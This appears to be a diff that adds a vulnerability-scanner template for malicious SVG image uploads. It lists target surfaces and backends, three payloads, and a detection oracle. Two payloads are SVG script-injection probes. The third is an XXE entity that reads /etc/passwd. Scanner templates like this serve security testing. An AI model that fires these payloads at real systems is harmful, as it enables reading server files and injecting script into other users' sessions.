@@ -1,0 +1,43 @@
+id: upload-svg-xxe-xss
+vuln_class: file-upload
+title: Malicious SVG/image upload carrying XSS or XXE payload
+tech_signature:
+  surface:
+  - upload
+  - avatar
+  - image
+  - logo
+  - icon
+  - profile
+  - media
+  - svg
+  backend:
+  - php
+  - java
+  - node
+  - imagemagick
+  - libxml
+injection_points:
+- in: multipart
+  field: file|avatar|image|logo|media
+payloads:
+- <svg xmlns="http://www.w3.org/2000/svg" onload="alert('MARKER')"/>
+- <?xml version="1.0"?><!DOCTYPE svg [<!ENTITY x SYSTEM "file:///etc/passwd">]><svg>&x;</svg>
+- <svg><script>alert('MARKER')</script></svg>
+mutations:
+- url-encode
+oracle:
+  type: dom-render
+  signal: the stored SVG is served inline and its script/entity triggers when viewed
+    (MARKER dialog fires, or file contents from the entity appear), rather than being
+    served as a static download or sanitized
+  detect:
+    marker_executes_in_dom: true
+severity: high
+impact_class: true
+waf_bypass: false
+chaining:
+- xxe-classic-file-read
+sources:
+- corpus: payloadsallthethings
+  ref: Upload Insecure Files/README.md
